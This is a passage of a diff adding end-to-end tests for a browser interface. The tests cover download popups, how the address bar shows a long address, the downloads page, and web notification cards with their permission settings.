+    await send("panel", { name: "media" }); await until("media", () => there("media")); await send("panel", { name: "media" }); await until("gone", async () => !await there("media"));
+  });
+  await test("a download shows below its button by itself, and can be stopped there", async () => {
+    await go(base, "Home"); await send("go", { text: base + "/slow-file" }); await popupOpen("slow-"); await until("its button", () => there("downloads")); await sleep(500); await shotPopup("files"); await shot("files-bar");
+    same(await run(await popup(), `document.querySelectorAll(".download").length`), 1, "rows"); await act("Pause"); await until("paused", async () => (await file()).paused); await until("said there", async () => (await popupText()).includes("Paused"));
+    await act("Continue"); await until("goes on", async () => !(await file()).paused); await act("Cancel"); await until("canceled", async () => (await file()).status === "Canceled"); await until("said there too", async () => (await popupText()).includes("Canceled"));
+    await until("goes by itself", async () => !(await popupText()), 9000);
+  });
+  await test("the whole address is shown, or only the site when that is chosen", async () => {
+    const long = `${base}/second#${"part-of-a-long-address/".repeat(12)}`; await go(long, "Second"); await until("there", async () => (await state()).address === long); const shown = async () => run(await ui(), `[$("address").value, $("address").scrollLeft]`);
+    same(await shown(), [long, 0], "all of it, from its start"); await shot("address-full");
+    await send("shortcut", { name: "settings" }); await seen("its switch", `!!document.querySelector('[aria-label="Full address"]')`);
+    await run(await ui(), `document.querySelector('[aria-label="Full address"]').click()`); await until("off", async () => !(await state()).look.full_address); await send("close_view");
+    await until("only the site", async () => (await shown())[0] === base.slice(7)); await shot("address-site");
+    await run(await ui(), `$("address").onfocus()`); await until("whole to change it", async () => (await shown())[0] === long); await run(await ui(), `$("address").onblur()`);
+    await send("set_look", { look: { ...(await state()).look, full_address: true } }); await until("whole again", async () => (await shown())[0] === long);
+  });
+  await test("one that is done says so, and its button opens the list again", async () => {
+    await send("go", { text: `${base}/file/list-browser-test-${stamp}.pdf` }); await popupOpen("list-browser"); await until("done", async () => (await popupText()).includes("Done")); await until("goes by itself", async () => !(await popupText()), 9000);
+    await click('[data-button="downloads"]'); await popupOpen("list-browser"); await sleep(5500); await popupOpen("list-browser"); await shotPopup("files-done");
+    await run(await popup(), `document.querySelector('[aria-label="Show all downloads"]').click()`); await until("its page", async () => (await state()).view === "downloads"); await popupGone(); await shot("files-page");
+    for (const name of fs.readdirSync(downloads).filter(n => n.includes(`browser-test-${stamp}`) || n.startsWith(`slow-${stamp}`))) fs.rmSync(path.join(downloads, name), { force: true });
+  });
+}
+if (!withKeys && (!wantedPart || wantedPart === 16)) {
+  part = 16;
+  if (wantedPart !== 16) { await stop(); await launch(); }
+  const cards = async () => (await targets()).find(t => t.url === "https://browser-ui.invalid/notices"), seen = async (what, expression) => until(what, async () => run(await ui(), expression));
+  const read = async () => { const t = await cards(); return t ? run(t, `[...document.querySelectorAll(".notice:not(.leaves)")].map(n => [n.querySelector(".host").textContent, n.querySelector("b").textContent, n.querySelector("p")?.textContent ?? ""])`) : []; };
+  const press = async (selector, n = 0) => run(await cards(), `document.querySelectorAll(${JSON.stringify(selector)})[${n}].click()`);
+  const ring = async (title, options = {}) => run(await site(base + "/"), `(() => { const n = new Notification(${JSON.stringify(title)}, ${JSON.stringify(options)}); window.told ??= []; for (const e of ["show", "click", "close"]) n.addEventListener(e, () => told.push(e + ":" + n.title)); return n.title; })()`);
+  const told = async () => run(await site(base + "/"), "window.told ?? []"), host = base.slice(7), gone = async () => until("no cards", async () => { const t = await cards(); return !t || !(await run(t, `document.querySelectorAll(".notice").length`)); });
+  await test("a site that was allowed shows its notification as a card of Dust's", async () => {
+    await go(base, "Home"); const answer = run(await site(base + "/"), "Notification.requestPermission()", { userGesture: true });
+    await until("question", async () => (await state()).prompt?.text.includes("show notifications")); await send("answer", { id: (await state()).prompt.id, allow: true, always: true }); same(await answer, "granted", "answer");
+    await ring("Ahmed sent a message", { body: "The lesson starts at eight. <b>Bring</b> the book." }); await until("card", async () => (await read()).length === 1, 20000);
+    same(await read(), [[host, "Ahmed sent a message", "The lesson starts at eight. <b>Bring</b> the book."]], "what it says, as text"); await until("the page knows", async () => (await told()).includes("show:Ahmed sent a message")); await sleep(500); await shot("notice", await cards());
+  });
+  await test("the page still knows that it may after a visit, and a click opens its tab", async () => {
+    await gone().catch(() => press(".does [aria-label=Close]")); await go(base + "/second", "Second"); await go(base, "Home"); await until("known at once", async () => await run(await site(base + "/"), "Notification.permission") === "granted");
+    const first = (await state()).active; await send("new_tab"); await until("another tab", async () => (await state()).active !== first);
+    await ring("Come back"); await until("card", async () => (await read()).some(c => c[1] === "Come back")); await press(".notice"); await until("its tab", async () => (await state()).active === first); await gone();
+    await until("the page heard", async () => (await told()).includes("click:Come back"));
+  });
+  await test("what a service worker is asked to show looks the same, and one with the same tag takes its place", async () => {
+    await run(await site(base + "/"), `navigator.serviceWorker.register("/worker.js").then(() => navigator.serviceWorker.ready).then(r => r.showNotification("From the worker", { body: "one", tag: "chat", requireInteraction: true, actions: [{ action: "a", title: "b" }] }))`); await until("card", async () => (await read()).some(c => c[1] === "From the worker"));
+    await ring("Newer", { tag: "chat", requireInteraction: true }); await until("one card", async () => { const c = await read(); return c.length === 1 && c[0][1] === "Newer"; }); await sleep(7600); same((await read()).length, 1, "stays, as it asked"); await press(".does [aria-label=Close]"); await gone();
+  });
+  await test("many are a short list, and go by themselves or all at once", async () => {
+    for (let i = 1; i <= 5; i++) await ring(`Number ${i}`); await until("three", async () => { const c = await read(); return c.length === 3 && c[2][1] === "Number 5"; }); same((await read()).map(c => c[1]), ["Number 3", "Number 4", "Number 5"], "the newest"); same(await run(await cards(), `document.querySelector(".many span").textContent`), "2 more", "the rest"); await sleep(500); await shot("notices", await cards());
+    await press(".many button"); await gone(); await ring("Short"); await until("card", async () => (await read()).length === 1); await until("goes by itself", async () => !(await read()).length, 10000);
+  });
+  await test("the settings list the site, show how one looks, and hide what they say", async () => {
+    await send("shortcut", { name: "settings" }); await seen("settings", `!!document.querySelector('[data-section="notices"]')`); await run(await ui(), `document.querySelector('[data-section="notices"]').click()`); await seen("the site", `document.querySelector(".notice-site")?.textContent.includes(${JSON.stringify(host)})`); await shot("notice-settings");
+    await run(await ui(), `[...document.querySelectorAll("button")].find(b => b.textContent === "Show one").click()`); await until("shown", async () => (await read()).some(c => c[0] === "Dust")); await press(".does [aria-label=Close]"); await gone();
+    await run(await ui(), `document.querySelector('[aria-label="Show what they say"]').click()`); await until("kept", async () => !(await state()).settings.notice_text); await ring("Secret", { body: "words" }); await until("only from whom", async () => JSON.stringify(await read()) === JSON.stringify([[host, "New notification", ""]]));
+    await press(".does [aria-label=Close]"); await gone(); await send("choose", { choice: { notice_text: true } });
+  });
+  await test("the bell on a card turns the site off, and settings turn it on again", async () => {
+    await ring("One too many"); await until("card", async () => (await read()).length === 1); await press(".does button"); await gone(); await until("denied", async () => await run(await site(base + "/"), "Notification.permission") === "denied");
+    await run(await site(base + "/"), `new Notification("Ignored"); 0`); await sleep(500); same(await read(), [], "nothing"); await seen("blocked in the list", `document.querySelector(".notice-site")?.textContent.includes("Blocked")`);
+    await run(await ui(), `document.querySelector(".notice-site input").click()`); await until("granted", async () => await run(await site(base + "/"), "Notification.permission") === "granted"); await ring("Back again"); await until("card", async () => (await read()).length === 1); await press(".does [aria-label=Close]"); await gone();
   });
 }
 } catch (e) { failed++; console.log(e.message); } finally {
